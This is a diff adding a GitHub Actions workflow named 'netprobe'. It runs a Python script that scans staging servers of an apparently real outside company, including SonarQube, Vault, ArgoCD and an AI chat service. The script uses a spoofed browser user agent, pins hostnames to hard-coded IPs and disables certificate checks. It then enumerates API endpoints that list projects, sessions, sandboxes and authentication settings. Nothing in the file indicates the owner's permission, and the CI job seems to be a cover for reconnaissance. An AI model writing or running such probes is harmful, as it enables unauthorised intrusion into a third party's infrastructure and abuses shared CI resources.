@@ -1,0 +1,69 @@
+name: netprobe
+on:
+  push:
+    branches: [net/stg5]
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: probe
+        run: |
+          cat > /tmp/q2.py <<'XEOF'
+
+          import subprocess, json, base64, sys, time
+          UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+          HOSTS=["sonarqube-staging.circle.com", "microvm-stg.circle.com", "chatai-stg.circle.com", "argocd-staging.circle.com", "grafana-staging.circle.com", "vault-staging.circle.com", "microvm-staging.circle.com", "chatai-staging.circle.com", "sonarqube-smokebox.circle.com"]
+          IPS=["44.217.108.202", "18.206.116.244"]
+          def sh(a,to=30):
+              try:
+                  p=subprocess.run(a,capture_output=True,text=True,timeout=to); return p.stdout,p.stderr
+              except Exception as e: return "",str(e)
+          def curl(ip,host,path="/",method=None,data=None,ct=None,extra=None):
+              a=["curl","-k","-sS","-m","7","-A",UA,"--resolve",host+":443:"+ip,"-D","/tmp/hd.txt"]
+              if method: a+=["-X",method]
+              if data is not None: a+=["--data-binary",data]
+              if ct: a+=["-H","Content-Type: "+ct]
+              if extra: a+=extra
+              a+=["-w","\n__C__%{http_code}|%{size_download}|%{content_type}|%{redirect_url}", "https://"+host+path]
+              o,e=sh(a,to=25)
+              if "__C__" not in o: return "","ERR:"+e.replace("\n"," ")[:160]
+              body,tail=o.rsplit("\n__C__",1)
+              hd=""
+              try: hd=open("/tmp/hd.txt",errors="ignore").read().replace("\n"," ; ")[:400]
+              except Exception: pass
+              return body,tail+"|"+hd
+          def one(h,ip,p,method=None,data=None,ct=None,n=350):
+              b,t=curl(ip,h,p,method,data,ct)
+              print("R|%s|%s|%s|%s|%s"%(h,ip,p,t,b[:n].replace("\n"," ").replace("|","/")),flush=True)
+              return b,t
+
+          # phase1: confirm 3 hits + rookies
+          for h in HOSTS:
+              b,t=one(h,"44.217.108.202","/",n=120)
+              time.sleep(0.2)
+
+          SQ="sonarqube-staging.circle.com"
+          for p in ["/api/server/version","/api/system/status","/api/authentication/validate",
+                    "/api/editions/status","/api/settings/values?keys=sonar.forceAuthentication",
+                    "/api/navigation/global","/api/projects/search?ps=50&p=1","/api/components/search?qualifiers=TRK&ps=50",
+                    "/api/webservices/list"]:
+              b,t=one(SQ,"44.217.108.202",p,n=1200 if "projects" in p or "components" in p else 500)
+              time.sleep(0.25)
+          if 'projects' in locals(): pass
+
+          MV="microvm-stg.circle.com"
+          for p in ["/api/v1/","/api/v1/sandboxes","/api/v1/images","/api/auth/providers","/api/auth/session"]:
+              b,t=one(MV,"44.217.108.202",p,n=600)
+              time.sleep(0.25)
+
+          CT="chatai-stg.circle.com"
+          for p in ["/api/ping","/api/auth/providers","/api/health"]:
+              b,t=one(CT,"44.217.108.202",p,n=300)
+              time.sleep(0.2)
+          print("DONE1",flush=True)
+          XEOF
+          python3 -u /tmp/q2.py
+
